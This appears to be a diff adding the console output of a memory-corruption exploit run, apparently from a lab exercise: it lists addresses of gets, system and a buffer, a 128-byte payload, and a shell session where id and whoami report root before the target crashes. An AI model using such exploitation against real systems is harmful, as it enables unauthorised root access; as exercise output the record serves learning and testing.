@@ -1,0 +1,12 @@
+[*] method      direct
+[*] gets        0x8048460
+[*] system      0x8048490
+[*] buf2        0x804a080
+[*] payload     128 bytes
+sh$ id
+uid=0(root) gid=0(root) groups=0(root)
+sh$ whoami
+root
+sh$ pwd
+/work/exp2a
+[+] shell obtained, 3 commands executed; target exit status -11
